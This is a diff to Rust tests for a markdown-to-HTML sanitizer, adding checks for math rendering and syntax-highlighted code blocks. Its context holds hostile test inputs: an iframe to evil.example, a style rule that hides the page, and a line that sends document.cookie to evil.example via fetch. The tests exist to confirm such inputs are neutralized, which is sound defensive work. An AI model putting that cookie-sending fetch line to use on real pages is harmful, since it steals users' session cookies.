@@ -89,6 +89,13 @@ fn data_url_markdown_image_is_neutralized() {
 }
 
 #[test]
+fn rich_mixed_math_and_money_guard_stay_safe() {
+    let md = "价格 \\$100\\$ 或 $100 $ 不变；行内 $E=mc^2$ 与块级 $$a^2+b^2=c^2$$ 并存，还有 $$$x$$$。";
+    let html = assert_safe(md);
+    assert!(html.contains("data:image/svg+xml;base64,"), "math svg missing: {html}");
+}
+
+#[test]
 fn iframe_and_style_are_stripped() {
     let html = assert_safe(
         "<iframe src=\"https://evil.example\"></iframe>\n\n<style>body{display:none}</style>",
@@ -131,7 +138,24 @@ fetch('https://evil.example/?c=' + document.cookie)
     assert!(html.contains("<h1>安全标题</h1>"));
     assert!(html.contains("https://example.com/doc"));
     assert!(html.contains("./other.md"));
-    assert!(html.contains("&lt;script&gt;"), "代码块内的 script 被转义成文本：{html}");
+    // 围栏代码内启用语义高亮后，尖括号与标签名仍严格转义，去标签纯文本含 &lt;script&gt;
+    let stripped = {
+        let mut s = String::with_capacity(html.len());
+        let mut in_tag = false;
+        for c in html.chars() {
+            match c {
+                '<' => in_tag = true,
+                '>' => in_tag = false,
+                _ if !in_tag => s.push(c),
+                _ => {}
+            }
+        }
+        s
+    };
+    assert!(
+        stripped.contains("&lt;script&gt;"),
+        "代码块内的 script 被转义成文本：{html}"
+    );
     assert!(!html.contains("<script"));
     assert!(!html.contains("<iframe"));
     assert!(!html.contains("<svg"));
@@ -178,7 +202,9 @@ fn main() { println!(\"<hi>\"); }
         "kejian-task",
         "kejian-done",
         "<blockquote>",
-        "<pre><code>",
+        "<pre class=\"kejian-code\"",
+        "<code class=\"hl-code\"",
+        "hl-kw",
         "&lt;hi&gt;",
         "<img src=\"https://example.com/p.png\"",
         "<table>",
